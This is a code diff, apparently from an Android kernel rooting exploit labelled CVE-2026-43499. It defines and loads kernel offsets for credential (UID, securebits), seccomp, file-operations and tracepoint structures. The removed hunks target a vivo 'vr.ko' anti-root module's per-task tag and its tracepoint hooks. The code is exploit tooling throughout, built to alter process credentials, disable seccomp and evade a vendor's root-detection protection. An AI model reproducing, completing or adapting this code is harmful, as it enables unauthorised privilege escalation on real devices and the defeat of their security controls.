@@ -98,11 +98,6 @@ uint32_t TASK_TASKS_OFF             = 0x550u;
 uint32_t TASK_THREAD_INFO_FLAGS_OFF = 0x0u;
 uint32_t TASK_SECCOMP_OFF           = 0x8e8u;
 
-/* ---- vivo vr.ko anti-root per-task tag (same GKI as PD2405) ---- */
-uint32_t VR_TAG_A_OFF       = 0x06;
-uint32_t VR_TAG_B_OFF       = 0x2cu;
-uint32_t VR_SYSCALL_TP_FLAG = 0x400u;
-
 /* ---- cred structure offsets (BTF) ---- */
 uint32_t CRED_UID_OFF          = 0x8u;
 uint32_t CRED_SECUREBITS_OFF   = 0x28u;
@@ -143,16 +138,6 @@ uint32_t FOPS_OPEN_OFF        = 0x68u;
 uint32_t FOPS_RELEASE_OFF     = 0x78u;
 uint32_t FOPS_SPLICE_READ_OFF = 0xb8u;
 uint32_t FOPS_SHOW_FDINFO_OFF = 0xd8u;
-
-/* ---- tracepoint struct offsets (BTF) ---- */
-uint32_t SYS_EXIT_TP_OFF            = 0x22a2220u;
-uint32_t RVH_COMMIT_CREDS_TP_OFF    = 0x22bbc70u;
-uint32_t TRACEPOINT_PROBESTUB_OFF   = 0x30u;
-uint32_t TRACEPOINT_FUNCS_OFF       = 0x48u;
-uint32_t TRACEPOINT_FUNC_STRIDE     = 0x18u;
-uint32_t TRACEPOINT_FUNC_FUNC_OFF   = 0x00u;
-uint32_t VR_COMMIT_TO_SYSEXIT_DELTA = 0x60u;
-uint32_t VR_KERNEL_IMAGE_MAX        = 0x4000000u;
 
 /* ---- CVE-2026-43499 patch-config file loading ---- */
 
@@ -356,11 +341,6 @@ bool load_cve2026_43499_config(const char *json_text) {
   LOAD_U32(TASK_THREAD_INFO_FLAGS_OFF);
   LOAD_U32(TASK_SECCOMP_OFF);
 
-  /* vivo vr.ko */
-  LOAD_U32(VR_TAG_A_OFF);
-  LOAD_U32(VR_TAG_B_OFF);
-  LOAD_U32(VR_SYSCALL_TP_FLAG);
-
   /* struct cred */
   LOAD_U32(CRED_UID_OFF);
   LOAD_U32(CRED_SECUREBITS_OFF);
@@ -401,16 +381,6 @@ bool load_cve2026_43499_config(const char *json_text) {
   LOAD_U32(FOPS_RELEASE_OFF);
   LOAD_U32(FOPS_SPLICE_READ_OFF);
   LOAD_U32(FOPS_SHOW_FDINFO_OFF);
-
-  /* tracepoint */
-  LOAD_U32(SYS_EXIT_TP_OFF);
-  LOAD_U32(RVH_COMMIT_CREDS_TP_OFF);
-  LOAD_U32(TRACEPOINT_PROBESTUB_OFF);
-  LOAD_U32(TRACEPOINT_FUNCS_OFF);
-  LOAD_U32(TRACEPOINT_FUNC_STRIDE);
-  LOAD_U32(TRACEPOINT_FUNC_FUNC_OFF);
-  LOAD_U32(VR_COMMIT_TO_SYSEXIT_DELTA);
-  LOAD_U32(VR_KERNEL_IMAGE_MAX);
 
 #undef LOAD_U32
 #undef LOAD_U64
